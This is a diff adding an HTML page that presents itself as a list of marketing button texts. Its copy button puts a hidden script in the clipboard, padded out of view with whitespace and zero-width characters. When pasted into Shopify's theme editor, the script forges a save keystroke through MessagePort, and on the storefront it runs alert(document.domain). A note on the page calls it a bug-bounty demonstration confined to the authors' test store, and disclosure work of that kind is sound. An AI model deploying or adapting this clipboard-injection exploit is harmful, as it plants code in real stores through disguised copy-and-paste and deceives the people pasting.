@@ -1,0 +1,31 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>Button text ideas</title>
+<style>body{font:17px sans-serif;margin:40px;max-width:640px}li{margin:14px 0}button{margin-left:12px;padding:5px 12px}small{color:#666}</style>
+<h1>Button texts that sell</h1>
+<p>Pick a text and copy it.</p>
+<ul><li><span>Shop the sale</span><button>Copy</button></li></ul>
+<p id="s"></p>
+<p><small>Security demonstration for Shopify's bug bounty, used only on our own test store. The copied text looks like "Shop the sale", but it also holds a script. In the theme editor's preview it presses Save, on the store it shows alert(document.domain).</small></p>
+<script id="payload" type="text/plain">
+(()=>{
+if(location.hostname!=='xenoids-sh4-us.myshopify.com')return;
+if(!(window.Shopify&&Shopify.designMode)){alert(document.domain);return}
+if(window.zq6002)return; window.zq6002=1;
+let port=null; const send=MessagePort.prototype.postMessage;
+MessagePort.prototype.postMessage=function(...a){port=this;return send.apply(this,a)};
+const ev={key:'s',code:'KeyS',keyCode:83,ctrlKey:true,bubbles:true,cancelable:true};
+let n=0; const t=setInterval(()=>{
+ window.dispatchEvent(new Event('scroll')); document.dispatchEvent(new Event('scroll'));
+ if(port&&++n>3){const p={type:'keydown',event:ev}; send.call(port,{type:'StorefrontEvent::UserInteractionEvent',payload:p})}
+ if(n>6)clearInterval(t)
+},1000)
+})()
+</script>
+<script>
+const esc=x=>x.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+const pad=(' '.repeat(90)+'\u200b').repeat(16);
+const code=document.getElementById('payload').textContent.replace(/\n/g,' ').replace(/\{(?=\{)/g,'{ ').replace(/\}(?=\})/g,'} ');
+const value='Shop the sale'+pad+esc('<script>'+code+'<\/script>')+pad;
+document.addEventListener('copy',e=>{e.preventDefault();e.clipboardData.setData('text/html',value);e.clipboardData.setData('text/plain','Shop the sale')});
+document.querySelector('button').onclick=()=>{const r=document.createRange();r.selectNodeContents(document.querySelector('span'));const g=getSelection();g.removeAllRanges();g.addRange(r);document.execCommand('copy');document.getElementById('s').textContent='Copied: Shop the sale'};
+</script>
